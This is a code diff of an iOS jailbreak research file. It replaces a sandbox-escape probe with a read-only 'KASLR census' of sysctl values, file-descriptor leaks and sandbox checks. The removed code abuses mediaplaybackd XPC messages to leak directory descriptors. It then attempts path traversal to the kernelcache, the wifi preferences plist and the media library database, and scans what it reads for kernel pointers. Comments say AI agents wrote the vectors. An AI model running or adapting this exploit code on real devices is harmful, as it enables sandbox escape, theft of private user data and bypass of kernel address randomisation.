@@ -33,6 +33,12 @@ extern kern_return_t bootstrap_look_up(mach_port_t bp, const char *service_name,
 #include <sys/syscall.h>
 #include <sys/sysctl.h>
 #include <dirent.h>
+// Explicit rather than transitive via Foundation: JB88 leans on all three heavily
+// (errno/strerror for the sysctl walk and the sandbox matrix, malloc/free for the
+// 256KB panic-log read buffer, memcpy for the unaligned kernel-pointer scan).
+#include <errno.h>
+#include <string.h>
+#include <stdlib.h>
 #import "IOSurfaceResearch.h"
 
 #pragma mark - IOSurface / IOKit symbol types
@@ -140,6 +146,29 @@ static NSString *isr_docs_path(NSString *name) {
 static void isr_checkpoint(NSString *name, NSDictionary *state) {
     NSData *data = [NSJSONSerialization dataWithJSONObject:state options:NSJSONWritingSortedKeys error:nil];
     if (data) [data writeToFile:isr_docs_path(name) atomically:YES];
+}
+
+/// Append one line to an on-disk log and fsync it.
+/// The in-app log view is lost if the app is killed (watchdog, jetsam, a fault in a later
+/// vector), which has already cost us whole runs. This survives that.
+static void isr_append_log(NSString *name, NSString *line) {
+    if (!name || !line) return;
+    const char *cpath = [isr_docs_path(name) fileSystemRepresentation];
+    if (!cpath) return;
+    int fd = open(cpath, O_WRONLY | O_CREAT | O_APPEND, 0644);
+    if (fd < 0) return;
+    const char *bytes = [[line stringByAppendingString:@"\n"] UTF8String];
+    if (bytes) {
+        size_t len = strlen(bytes);
+        size_t off = 0;
+        while (off < len) {
+            ssize_t w = write(fd, bytes + off, len - off);
+            if (w <= 0) break;
+            off += (size_t)w;
+        }
+        fsync(fd);
+    }
+    close(fd);
 }
 
 static NSDictionary *isr_default_surface_params(size_t w, size_t h) {
@@ -55672,467 +55701,2188 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
     });
 }
 
-#pragma mark - JB88: dirfd escape — fdopendir + openat traversal via leaked directory fd
+#pragma mark - JB88: Censo KASLR — identidad + walk completo de sysctl + dirfd + matriz sandbox
 
-void iosurface_dirfd_escape(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+// JB88 fusiona lo util de dos implementaciones independientes. Cada vector fue
+// escrito por un agente y luego auditado por dos revisores adversariales con
+// lentes distintas (correccion de ABI, y seguridad en runtime). Se corrigieron
+// 4 defectos clase-crash y 22 de resultado-incorrecto antes de compilar.
+//
+// A  stamp de identidad del build          (sysctlbyname directo)
+// B  walk COMPLETO del arbol MIB de sysctl (la superficie grande sin examinar)
+// C  enumeracion del dirfd filtrado por XPC + re-leak por ruta
+// D  matriz de sandbox_check               (separa denegacion de sandbox de rechazo del kernel)
+//
+// Todo es de solo lectura. Ningun vector escribe, mapea ni modifica nada.
+void iosurface_kaslr_census(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
         atomic_store(&g_isr_stop, false);
         NSMutableDictionary *results = [NSMutableDictionary dictionary];
-        results[@"probe"] = @"JB88_dirfd_escape";
+        results[@"probe"] = @"JB88_kaslr_census";
 
-        log(@"JB88: === dirfd ESCAPE: leak directory fd, then fdopendir + openat ===");
-        log(@"JB88: Premise: sandbox authorized the dirfd; openat relative to it may not recheck");
+        log(@"JB88: ===== CENSO KASLR =====");
+        log(@"JB88: A=identidad  B=walk sysctl  C=dirfd+releak  D=matriz sandbox");
+        isr_append_log(@"JB88-census.log", @"===== JB88 censo KASLR: inicio =====");
 
-        __block int total_kslide_hits = 0;
-        __block uint64_t found_slide = 0;
-        __block int dirs_leaked = 0;
-        __block int files_opened = 0;
-        __block int bytes_read = 0;
-
-        void *cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia", RTLD_NOW | RTLD_LOCAL);
-        if (!cm) {
-            log(@"JB88: FAIL dlopen CoreMedia");
-            results[@"verdict"] = @"FAIL_DLOPEN";
-            done(results);
-            return;
-        }
-
-        typedef int (*fn_fig_basic)(uint32_t, uint64_t, void **);
-        typedef int (*fn_fig_begin)(void *);
-        typedef int (*fn_fig_comp)(void *, void **);
-        typedef int (*fn_fig_recip)(void *, void *, const char *, void **);
-        typedef int (*fn_fig_seturl)(void *, const char *, void *);
-        fn_fig_basic fBasic = (fn_fig_basic)dlsym(cm, "FigXPCCreateBasicMessage");
-        fn_fig_begin fBegin = (fn_fig_begin)dlsym(cm, "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1");
-        fn_fig_comp fComp = (fn_fig_comp)dlsym(cm, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2");
-        fn_fig_recip fRecip = (fn_fig_recip)dlsym(cm, "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2");
-        fn_fig_seturl fSetURL = (fn_fig_seturl)dlsym(cm, "FigXPCMessageSetCFURL");
-
-        typedef void *(*fn_xconn_create)(const char *, void *, uint64_t);
-        typedef void (*fn_xset_eh)(void *, void (^)(void *));
-        typedef void (*fn_xresume)(void *);
-        typedef void (*fn_xsend_reply)(void *, void *, void *, void (^)(void *));
-        typedef void *(*fn_xget_val)(void *, const char *);
-        typedef uint64_t (*fn_xget_u64)(void *, const char *);
-        typedef void (*fn_xset_u64)(void *, const char *, uint64_t);
-        typedef int (*fn_xdup_fd)(void *, const char *);
-        typedef int64_t (*fn_xget_i64)(void *, const char *);
-        typedef void (*fn_xretain)(void *);
-        typedef void (*fn_xrelease)(void *);
-        typedef void *(*fn_xget_type)(void *);
-        typedef const char *(*fn_xtype_name)(void *);
-
-        fn_xconn_create xConnCreate = (fn_xconn_create)dlsym(RTLD_DEFAULT, "xpc_connection_create_mach_service");
-        fn_xset_eh xSetEH = (fn_xset_eh)dlsym(RTLD_DEFAULT, "xpc_connection_set_event_handler");
-        fn_xresume xResume = (fn_xresume)dlsym(RTLD_DEFAULT, "xpc_connection_resume");
-        fn_xsend_reply xSendReply = (fn_xsend_reply)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
-        fn_xget_val xGetVal = (fn_xget_val)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_value");
-        fn_xget_u64 xGetU64 = (fn_xget_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_uint64");
-        fn_xset_u64 xSetU64 = (fn_xset_u64)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_uint64");
-        fn_xdup_fd xDupFd = (fn_xdup_fd)dlsym(RTLD_DEFAULT, "xpc_dictionary_dup_fd");
-        fn_xget_i64 xGetI64 = (fn_xget_i64)dlsym(RTLD_DEFAULT, "xpc_dictionary_get_int64");
-        fn_xretain xRetain = (fn_xretain)dlsym(RTLD_DEFAULT, "xpc_retain");
-        fn_xrelease xRelease = (fn_xrelease)dlsym(RTLD_DEFAULT, "xpc_release");
-        fn_xget_type xGetType = (fn_xget_type)dlsym(RTLD_DEFAULT, "xpc_get_type");
-        fn_xtype_name xTypeName = (fn_xtype_name)dlsym(RTLD_DEFAULT, "xpc_type_get_name");
-
-        if (!fBasic || !fSetURL || !xConnCreate || !xSetEH || !xResume || !xSendReply ||
-            !xGetVal || !xRetain || !xRelease || !xDupFd) {
-            log(@"JB88: FAIL missing critical symbols");
-            results[@"verdict"] = @"FAIL_SYMBOLS";
-            done(results);
-            return;
-        }
-
-        void *conn = xConnCreate("com.apple.coremedia.mediaplaybackd.bytestream.xpc", NULL, 0);
-        if (!conn) {
-            log(@"JB88: FAIL xpc_connection_create NULL");
-            results[@"verdict"] = @"FAIL_XPC";
-            done(results);
-            return;
-        }
-        xSetEH(conn, ^(void *obj) { (void)obj; });
-        xResume(conn);
-        log(@"JB88: XPC connection up");
-
-        // ── Handshake (same as JB77/JB86) ──
-        void *rp1Msg = NULL;
-        if (fBasic(0x2e727031, 0, &rp1Msg) == 0 && rp1Msg) {
-            dispatch_semaphore_t sem1 = dispatch_semaphore_create(0);
-            __block void *r1 = NULL;
-            __block NSString *t1 = @"?";
-            xSendReply(conn, rp1Msg, NULL, ^(void *obj) {
-                if (!obj) { dispatch_semaphore_signal(sem1); return; }
-                if (xGetType && xTypeName) {
-                    void *tp = xGetType(obj);
-                    if (tp) { const char *n = xTypeName(tp); if (n) t1 = [NSString stringWithUTF8String:n]; }
-                }
-                if ([t1 isEqualToString:@"dictionary"]) { xRetain(obj); r1 = obj; }
-                dispatch_semaphore_signal(sem1);
-            });
-            dispatch_semaphore_wait(sem1, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
-            log([NSString stringWithFormat:@"JB88: .rp1 reply=%@", t1]);
-            if (r1) {
-                void *rp2Msg = NULL;
-                if (fRecip && fBasic(0x2e727032, 0, &rp2Msg) == 0 && rp2Msg) {
-                    void *recip = NULL;
-                    fRecip(r1, rp2Msg, "mconf", &recip);
-                    dispatch_semaphore_t sem2 = dispatch_semaphore_create(0);
-                    xSendReply(conn, rp2Msg, NULL, ^(void *obj) {
-                        if (obj) { xRetain(obj); xRelease(obj); }
-                        dispatch_semaphore_signal(sem2);
-                    });
-                    dispatch_semaphore_wait(sem2, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
-                    xRelease(rp2Msg);
-                }
-                xRelease(r1);
+        // ===================== VECTOR A: BUILD IDENTITY STAMP =====================
+        // Read-only. sysctlbyname()/sysctlnametomib()/gettimeofday() are SDK-declared in
+        // <sys/sysctl.h> and <sys/time.h>, both already #included in this file, and are
+        // called DIRECTLY: no dlsym, no hand-written typedef, no varargs (rule 10).
+        // Every identifier below carries the a88_ prefix, because A/B/C/D are pasted
+        // sequentially into ONE function body and share one scope.
+        // All C arrays are declared inside this vector's own scopes and are never captured
+        // by the a88_emit block, so rule 6 holds. There is no early return and no goto, so
+        // nothing here can strand a later declaration (rules 3/4).
+        // PROBE PREFIX: JB88-A: is kept. The old colliding probe iosurface_dirfd_escape is
+        // deleted as part of this change, so the prefix is free.
+        NSMutableDictionary *a88_id = [NSMutableDictionary dictionary];
+        int a88_ok = 0, a88_denied = 0, a88_absent = 0, a88_other = 0;
+        int a88_node = 0;        // EXISTS but no readable leaf -- NOT the same fact as absent
+        int a88_mib_ok = 0;      // how often the sysctlnametomib existence oracle answered
+        // Bounded emitter: log() drives a SwiftUI @State append + scrollTo on the main
+        // thread and isr_append_log is an open/write/fsync/close, so detail lines are
+        // capped (rule: at most ~40 per vector, then count silently). Counters mutated
+        // inside an ObjC block must be __block (rule 5).
+        __block int a88_lines = 0;
+        __block int a88_suppressed = 0;
+        const int a88_line_cap = 40;
+        void (^a88_emit)(NSString *) = ^(NSString *a88_line) {
+            if (a88_line == nil) { return; }
+            if (a88_lines < a88_line_cap) {
+                a88_lines++;
+                log(a88_line);
+                isr_append_log(@"JB88-census.log", a88_line);
+            } else {
+                a88_suppressed++;
             }
-            xRelease(rp1Msg);
-        }
-
-        void *orgMsg = NULL;
-        if (fBasic(0x2e6f7267, 0, &orgMsg) == 0 && orgMsg) {
-            if (fBegin) fBegin(orgMsg);
-            dispatch_semaphore_t sem3 = dispatch_semaphore_create(0);
-            __block void *orReply = NULL;
-            __block NSString *orType = @"?";
-            xSendReply(conn, orgMsg, NULL, ^(void *obj) {
-                if (!obj) { dispatch_semaphore_signal(sem3); return; }
-                if (xGetType && xTypeName) {
-                    void *tp = xGetType(obj);
-                    if (tp) { const char *n = xTypeName(tp); if (n) orType = [NSString stringWithUTF8String:n]; }
-                }
-                if ([orType isEqualToString:@"dictionary"]) { xRetain(obj); orReply = obj; }
-                dispatch_semaphore_signal(sem3);
-            });
-            dispatch_semaphore_wait(sem3, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
-            log([NSString stringWithFormat:@"JB88: .org reply=%@", orType]);
-            if (orReply && fComp) { void *origin = NULL; fComp(orReply, &origin); }
-            if (orReply) xRelease(orReply);
-            xRelease(orgMsg);
-        }
-        log(@"JB88: Handshake complete");
-
-        // ── Scanner: look for kernel slide markers in a buffer ──
-        int (^scanForSlide)(const uint8_t *, size_t, NSString *) = ^int(const uint8_t *buf, size_t len, NSString *tag) {
-            int hits = 0;
-            NSData *d = [NSData dataWithBytes:buf length:len];
-            NSString *txt = [[NSString alloc] initWithData:d encoding:NSUTF8StringEncoding];
-            if (!txt) txt = [[NSString alloc] initWithData:d encoding:NSASCIIStringEncoding];
-            if (txt) {
-                NSArray *markers = @[@"kernelSlide", @"kernel_slide", @"slide", @"kernelCacheUUID",
-                                     @"kernelCacheBase", @"KernelCacheBase", @"vmPageSize", @"panic"];
-                for (NSString *m in markers) {
-                    NSRange r = [txt rangeOfString:m];
-                    if (r.location != NSNotFound) {
-                        NSUInteger from = r.location;
-                        NSUInteger to = MIN(from + 160, [txt length]);
-                        NSString *snip = [txt substringWithRange:NSMakeRange(from, to - from)];
-                        snip = [snip stringByReplacingOccurrencesOfString:@"\n" withString:@" "];
-                        log([NSString stringWithFormat:@"JB88: MARKER[%@] '%@' -> %@", tag, m, snip]);
-                        hits++;
-                    }
-                }
-            }
-            const uint64_t *w = (const uint64_t *)buf;
-            size_t nw = len / 8;
-            for (size_t i = 0; i < nw; i++) {
-                uint64_t v = w[i];
-                if ((v >> 40) == 0xFFFFFE || (v >> 40) == 0xFFFFFF) {
-                    hits++;
-                    total_kslide_hits++;
-                    if (!found_slide) found_slide = v;
-                    log([NSString stringWithFormat:@"JB88: KPTR[%@] off=%zu 0x%llx", tag, i * 8, v]);
-                }
-            }
-            return hits;
         };
+        a88_emit(@"JB88-A: === BUILD IDENTITY STAMP (direct sysctlbyname) ===");
 
-        // ── Leak a directory fd for a given path via Curl probe ──
-        int (^leakFd)(NSString *, NSString *) = ^int(NSString *tag, NSString *path) {
-            if (isr_stopped()) return -1;
-            CFURLRef cfURL = (__bridge CFURLRef)[NSURL fileURLWithPath:path];
-            void *msg = NULL;
-            if (fBasic(0x4375726c, 0, &msg) != 0 || !msg) return -1;
-            fSetURL(msg, "CreationURL", (void *)cfURL);
-            if (xSetU64) xSetU64(msg, "FileOpenOptions", 0);
-
-            dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-            __block void *rp = NULL;
-            __block NSString *rt = @"?";
-            xSendReply(conn, msg, NULL, ^(void *obj) {
-                if (!obj) { dispatch_semaphore_signal(sem); return; }
-                if (xGetType && xTypeName) {
-                    void *tp = xGetType(obj);
-                    if (tp) { const char *n = xTypeName(tp); if (n) rt = [NSString stringWithUTF8String:n]; }
-                }
-                if ([rt isEqualToString:@"dictionary"]) { xRetain(obj); rp = obj; }
-                dispatch_semaphore_signal(sem);
-            });
-            dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 8LL * NSEC_PER_SEC));
-            xRelease(msg);
-
-            if (!rp) { log([NSString stringWithFormat:@"JB88: [%@] no reply", tag]); return -1; }
-            void *details = xGetVal(rp, "ByteStreamDetails");
-            if (!details) {
-                int64_t err = xGetI64 ? xGetI64(rp, ".ErrorReturn") : 0;
-                log([NSString stringWithFormat:@"JB88: [%@] NO_STREAM err=%lld %@", tag, (long long)err, path]);
-                xRelease(rp);
-                return -1;
-            }
-            int fd = xDupFd(details, "FileDescriptor");
-            uint64_t oid = xGetU64 ? xGetU64(details, "ObjectID") : 0;
-
-            void *mD = NULL;
-            if (fBasic(0x646f6f6d, oid, &mD) == 0 && mD) {
-                dispatch_semaphore_t semD = dispatch_semaphore_create(0);
-                xSendReply(conn, mD, NULL, ^(void *obj) { (void)obj; dispatch_semaphore_signal(semD); });
-                dispatch_semaphore_wait(semD, dispatch_time(DISPATCH_TIME_NOW, 4LL * NSEC_PER_SEC));
-                xRelease(mD);
-            }
-            xRelease(rp);
-
-            if (fd >= 0) {
-                struct stat st;
-                int isdir = 0;
-                if (fstat(fd, &st) == 0) isdir = ((st.st_mode & S_IFMT) == S_IFDIR);
-                log([NSString stringWithFormat:@"JB88: [%@] LEAKED fd=%d %@ size=%lld %@",
-                     tag, fd, isdir ? @"DIR" : @"FILE", (long long)st.st_size, path]);
-                if (isdir) dirs_leaked++;
-            }
-            return fd;
-        };
-
-        // =====================================================================
-        // VECTOR A: CrashReporter dirfd -> readdir -> openat each .ips
-        // =====================================================================
-        log(@"JB88: === Vector A: CrashReporter dirfd enumeration + openat ===");
-        int pA_files = 0;
-
-        NSArray *crashDirs = @[
-            @[@"crashrep", @"/private/var/mobile/Library/Logs/CrashReporter"],
-            @[@"panics",   @"/private/var/mobile/Library/Logs/CrashReporter/Panics"],
-            @[@"retired",  @"/private/var/mobile/Library/Logs/CrashReporter/Retired"],
-            @[@"dsc",      @"/private/var/mobile/Library/Logs/CrashReporter/DiagnosticLogs"],
-            @[@"varlogs",  @"/private/var/logs"],
-            @[@"vmlogs",   @"/private/var/mobile/Library/Logs"],
-        ];
-
-        for (NSArray *cd in crashDirs) {
-            if (isr_stopped()) break;
-            NSString *tag = cd[0];
-            NSString *path = cd[1];
-            int dfd = leakFd(tag, path);
-            if (dfd < 0) continue;
-
-            int dfd2 = dup(dfd);
-            DIR *dp = fdopendir(dfd);
-            if (!dp) {
-                log([NSString stringWithFormat:@"JB88-A: [%@] fdopendir failed errno=%d", tag, errno]);
-                close(dfd);
-                if (dfd2 >= 0) close(dfd2);
-                continue;
-            }
-
-            NSMutableArray *names = [NSMutableArray array];
-            struct dirent *de;
-            while ((de = readdir(dp)) != NULL && [names count] < 200) {
-                NSString *nm = [NSString stringWithUTF8String:de->d_name];
-                if (!nm) continue;
-                if ([nm isEqualToString:@"."] || [nm isEqualToString:@".."]) continue;
-                [names addObject:nm];
-            }
-            log([NSString stringWithFormat:@"JB88-A: [%@] ENUMERATED %lu entries", tag, (unsigned long)[names count]]);
-            if ([names count] > 0) {
-                NSArray *sorted = [names sortedArrayUsingSelector:@selector(compare:)];
-                NSUInteger show = MIN((NSUInteger)40, [sorted count]);
-                log([NSString stringWithFormat:@"JB88-A: [%@] list=%@", tag,
-                     [[sorted subarrayWithRange:NSMakeRange(0, show)] componentsJoinedByString:@","]]);
-                results[[NSString stringWithFormat:@"dir_%@", tag]] = sorted;
-            }
-
-            // openat each promising entry relative to the authorized dirfd
-            for (NSString *nm in names) {
-                if (isr_stopped()) break;
-                BOOL interesting = ([nm hasSuffix:@".ips"] || [nm hasSuffix:@".panic"] ||
-                                    [nm hasSuffix:@".log"] || [nm hasSuffix:@".txt"] ||
-                                    [nm containsString:@"panic"] || [nm containsString:@"Kernel"] ||
-                                    [nm containsString:@"kernel"]);
-                if (!interesting) continue;
-
+        // ---- A.1 String leaves. hw.machine/model/target/product carry CTLFLAG_MASKED
+        //      (bsd/kern/kern_mib.c:1013-1016, hidden from a MIB walk) but are readable by
+        //      name. 1024 covers the largest: kern.bootargs is bounded by BOOT_LINE_LENGTH
+        //      == 1024 (pexpert/pexpert/arm64/boot.h:25) and kern.version is ~260 chars.
+        //      The stop check is hoisted into the loop condition AND the whole section is
+        //      guarded, so a stop takes effect at once instead of one iteration late.
+        if (!isr_stopped()) {
+            const char *a88_str[] = { "kern.ostype", "kern.osrelease", "kern.osversion",
+                "kern.osproductversion", "kern.osreleasetype", "hw.machine", "hw.model",
+                "hw.target", "hw.product", "kern.version" };
+            int a88_nstr = (int)(sizeof(a88_str) / sizeof(a88_str[0]));
+            for (int a88_i = 0; a88_i < a88_nstr && !isr_stopped(); a88_i++) {
+                char a88_sbuf[1024];
+                size_t a88_slen = sizeof(a88_sbuf);      // RE-INIT before EVERY call
+                memset(a88_sbuf, 0, sizeof(a88_sbuf));
                 errno = 0;
-                int ffd = openat(dfd2, [nm UTF8String], O_RDONLY);
-                if (ffd < 0) {
-                    log([NSString stringWithFormat:@"JB88-A: openat DENIED errno=%d (%s) %@", errno, strerror(errno), nm]);
-                    continue;
-                }
-                files_opened++;
-                pA_files++;
-
-                uint8_t fbuf[8192];
-                memset(fbuf, 0, sizeof(fbuf));
-                ssize_t got = read(ffd, fbuf, sizeof(fbuf));
-                close(ffd);
-                if (got <= 0) {
-                    log([NSString stringWithFormat:@"JB88-A: openat OK but read=%zd %@", got, nm]);
-                    continue;
-                }
-                bytes_read += (int)got;
-                log([NSString stringWithFormat:@"JB88-A: *** OPENED via openat: %@ (%zd bytes) ***", nm, got]);
-                scanForSlide(fbuf, (size_t)got, nm);
-            }
-
-            closedir(dp);
-            if (dfd2 >= 0) close(dfd2);
-        }
-
-        results[@"vecA_files"] = @(pA_files);
-        log([NSString stringWithFormat:@"JB88-A: Done. files_opened=%d", pA_files]);
-
-        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
-
-        // =====================================================================
-        // VECTOR B: path traversal with ../ from an authorized dirfd
-        // =====================================================================
-        log(@"JB88: === Vector B: openat ../ traversal from authorized dirfd ===");
-        int pB_hits = 0;
-
-        int tfd = leakFd(@"trav_base", @"/private/var/mobile/Library/Logs/CrashReporter");
-        if (tfd >= 0) {
-            NSArray *traversals = @[
-                @"../../../../../System/Library/Caches/com.apple.kernelcaches/kernelcache",
-                @"../../../../../System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e",
-                @"../../../../../private/var/db/dyld/dyld_shared_cache_arm64e",
-                @"../../../../..",
-                @"../../..",
-                @"../..",
-                @"..",
-                @"../../../Library/Preferences/com.apple.wifi.plist",
-                @"../../../Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb",
-            ];
-            for (NSString *tp in traversals) {
-                if (isr_stopped()) break;
-                errno = 0;
-                int ofd = openat(tfd, [tp UTF8String], O_RDONLY);
-                if (ofd < 0) {
-                    log([NSString stringWithFormat:@"JB88-B: traverse DENIED errno=%d (%s) %@", errno, strerror(errno), tp]);
-                    continue;
-                }
-                struct stat st;
-                int isdir = 0;
-                long long sz = -1;
-                if (fstat(ofd, &st) == 0) { isdir = ((st.st_mode & S_IFMT) == S_IFDIR); sz = (long long)st.st_size; }
-                log([NSString stringWithFormat:@"JB88-B: *** TRAVERSE OK %@ fd=%d %@ size=%lld ***",
-                     tp, ofd, isdir ? @"DIR" : @"FILE", sz]);
-                pB_hits++;
-
-                if (isdir) {
-                    int ddup = dup(ofd);
-                    DIR *tdp = fdopendir(ofd);
-                    if (tdp) {
-                        NSMutableArray *tn = [NSMutableArray array];
-                        struct dirent *tde;
-                        while ((tde = readdir(tdp)) != NULL && [tn count] < 60) {
-                            NSString *nm = [NSString stringWithUTF8String:tde->d_name];
-                            if (nm && ![nm isEqualToString:@"."] && ![nm isEqualToString:@".."]) [tn addObject:nm];
-                        }
-                        log([NSString stringWithFormat:@"JB88-B: traverse dir list=%@",
-                             [tn componentsJoinedByString:@","]]);
-                        closedir(tdp);
-                    } else {
-                        close(ofd);
-                    }
-                    if (ddup >= 0) close(ddup);
+                int a88_rc = sysctlbyname(a88_str[a88_i], a88_sbuf, &a88_slen, NULL, 0);
+                int a88_e = errno;
+                NSString *a88_k = [NSString stringWithUTF8String:a88_str[a88_i]];
+                // FIX: do not AND rc with slen. A successful read of ZERO bytes is an
+                // EMPTY value, not a failure with a fabricated errno of 0.
+                if (a88_rc == 0) {
+                    a88_sbuf[sizeof(a88_sbuf) - 1] = '\0';
+                    NSString *a88_v = (a88_slen > 0) ? [NSString stringWithUTF8String:a88_sbuf] : @"";
+                    if (a88_v == nil) { a88_v = @"<non-utf8>"; }
+                    a88_v = [a88_v stringByTrimmingCharactersInSet:[NSCharacterSet whitespaceAndNewlineCharacterSet]];
+                    a88_id[a88_k] = a88_v;
+                    a88_ok++;
+                    a88_emit([NSString stringWithFormat:@"JB88-A: %@ = \"%@\" (%lu bytes)", a88_k, a88_v, (unsigned long)a88_slen]);
                 } else {
-                    uint8_t tbuf[4096];
-                    memset(tbuf, 0, sizeof(tbuf));
-                    ssize_t tg = read(ofd, tbuf, sizeof(tbuf));
-                    close(ofd);
-                    if (tg > 0) {
-                        bytes_read += (int)tg;
-                        log([NSString stringWithFormat:@"JB88-B: traverse read %zd bytes from %@", tg, tp]);
-                        scanForSlide(tbuf, (size_t)tg, tp);
+                    if (a88_e == EPERM) { a88_denied++; }
+                    else if (a88_e == ENOENT) { a88_absent++; }
+                    else { a88_other++; }
+                    a88_id[a88_k] = [NSString stringWithFormat:@"FAIL rc=%d errno=%d", a88_rc, a88_e];
+                    a88_emit([NSString stringWithFormat:@"JB88-A: %@ = FAIL rc=%d errno=%d (%s) oldlen=%lu", a88_k, a88_rc, a88_e, strerror(a88_e), (unsigned long)a88_slen]);
+                }
+            }
+            usleep(2000);
+        }
+
+        // ---- A.2 Numeric leaves. Widths are the kernel's declared types, verified in
+        //      bsd/kern/kern_mib.c (xnu-11215.1.10):
+        //        :925 SYSCTL_QUAD(_hw, HW_MEMSIZE, memsize, ...)             -> 8
+        //        :882 SYSCTL_PROC(_hw, HW_NCPU, ncpu, CTLTYPE_INT ...)       -> 4
+        //        :892 SYSCTL_PROC(_hw, OID_AUTO, cpufamily, CTLTYPE_INT ...) -> 4
+        //        :896 SYSCTL_PROC(_hw, OID_AUTO, pagesize, CTLTYPE_QUAD ...) -> 8
+        //      FIX: the loop count is DERIVED from both arrays with sizeof and clamped to
+        //      the SHORTER of the two, so adding a name without a width can never read
+        //      a88_nsz[] out of bounds and hand sysctlbyname an uninitialized *oldlenp.
+        if (!isr_stopped()) {
+            const char *a88_num[] = { "hw.memsize", "hw.ncpu", "hw.cpufamily", "hw.pagesize" };
+            const int a88_nsz[] = { 8, 4, 4, 8 };
+            int a88_nnum = (int)(sizeof(a88_num) / sizeof(a88_num[0]));
+            int a88_nwid = (int)(sizeof(a88_nsz) / sizeof(a88_nsz[0]));
+            if (a88_nnum > a88_nwid) { a88_nnum = a88_nwid; }
+            for (int a88_i = 0; a88_i < a88_nnum && !isr_stopped(); a88_i++) {
+                uint64_t a88_uv = 0;                     // zero-filled: a 4-byte write leaves a clean u32
+                size_t a88_ulen = (size_t)a88_nsz[a88_i];  // RE-INIT before EVERY call
+                errno = 0;
+                int a88_rc = sysctlbyname(a88_num[a88_i], &a88_uv, &a88_ulen, NULL, 0);
+                int a88_e = errno;
+                NSString *a88_k = [NSString stringWithUTF8String:a88_num[a88_i]];
+                if (a88_rc == 0) {
+                    a88_id[a88_k] = @(a88_uv);
+                    a88_ok++;
+                    // Actually USE the returned oldlen as the cross-check it was sized to
+                    // be: a CTLTYPE change would otherwise pass silently.
+                    if (a88_ulen != (size_t)a88_nsz[a88_i]) {
+                        a88_id[[a88_k stringByAppendingString:@".width_mismatch"]] = @((unsigned long long)a88_ulen);
+                        a88_emit([NSString stringWithFormat:@"JB88-A: %@ = %llu (0x%llx) WIDTH_MISMATCH asked=%d got=%lu", a88_k, a88_uv, a88_uv, a88_nsz[a88_i], (unsigned long)a88_ulen]);
+                    } else {
+                        a88_emit([NSString stringWithFormat:@"JB88-A: %@ = %llu (0x%llx, %lu bytes)", a88_k, a88_uv, a88_uv, (unsigned long)a88_ulen]);
+                    }
+                } else {
+                    if (a88_e == EPERM) { a88_denied++; }
+                    else if (a88_e == ENOENT) { a88_absent++; }
+                    else { a88_other++; }
+                    a88_id[a88_k] = [NSString stringWithFormat:@"FAIL rc=%d errno=%d", a88_rc, a88_e];
+                    a88_emit([NSString stringWithFormat:@"JB88-A: %@ = FAIL rc=%d errno=%d (%s)", a88_k, a88_rc, a88_e, strerror(a88_e)]);
+                }
+            }
+        }
+
+        // ---- A.3 kern.boottime: CTLTYPE_STRUCT "S,timeval" (bsd/kern/kern_sysctl.c:2875-2897).
+        //      For a 64-bit proc sysctl_boottime() emits struct user64_timeval
+        //      {int64 tv_sec; int32 tv_usec;} = 16 bytes, byte-identical to the arm64
+        //      userspace struct timeval. Nothing after this section reads btv/bt_rc, so
+        //      scoping them inside the stop guard cannot strand a later declaration
+        //      (rule 3) and avoids charging a88_other for a run that was merely stopped.
+        if (!isr_stopped()) {
+            struct timeval a88_btv;
+            memset(&a88_btv, 0, sizeof(a88_btv));
+            size_t a88_btlen = sizeof(a88_btv);          // RE-INIT before EVERY call
+            errno = 0;
+            int a88_bt_rc = sysctlbyname("kern.boottime", &a88_btv, &a88_btlen, NULL, 0);
+            int a88_bt_e = errno;
+            if (a88_bt_rc == 0 && a88_btlen >= sizeof(a88_btv)) {
+                long long a88_bsec = (long long)a88_btv.tv_sec;
+                struct timeval a88_nowtv;
+                memset(&a88_nowtv, 0, sizeof(a88_nowtv));
+                gettimeofday(&a88_nowtv, NULL);
+                long long a88_up = (long long)a88_nowtv.tv_sec - a88_bsec;
+                a88_id[@"kern.boottime"] = @(a88_bsec);
+                a88_id[@"uptime_sec"] = @(a88_up);
+                a88_ok++;
+                a88_emit([NSString stringWithFormat:@"JB88-A: kern.boottime tv_sec=%lld tv_usec=%d uptime=%llds (%lu bytes)", a88_bsec, (int)a88_btv.tv_usec, a88_up, (unsigned long)a88_btlen]);
+                // NSDate is LOGGED ONLY, never stored: isr_checkpoint's NSJSONSerialization
+                // would silently drop the whole file on a non-JSON value.
+                a88_emit([NSString stringWithFormat:@"JB88-A: boot UTC = %@", [NSDate dateWithTimeIntervalSince1970:(NSTimeInterval)a88_bsec]]);
+            } else if (a88_bt_rc == 0) {
+                // FIX: a successful but SHORT read is not an errno failure. Reporting
+                // strerror(0) here would print "Undefined error: 0" and bury the fact that
+                // the struct shape, not the permission, was the problem.
+                a88_other++;
+                a88_id[@"kern.boottime"] = [NSString stringWithFormat:@"SHORT oldlen=%lu", (unsigned long)a88_btlen];
+                a88_emit([NSString stringWithFormat:@"JB88-A: kern.boottime = SHORT rc=%d oldlen=%lu (want %lu)", a88_bt_rc, (unsigned long)a88_btlen, (unsigned long)sizeof(a88_btv)]);
+            } else {
+                if (a88_bt_e == EPERM) { a88_denied++; }
+                else if (a88_bt_e == ENOENT) { a88_absent++; }
+                else { a88_other++; }
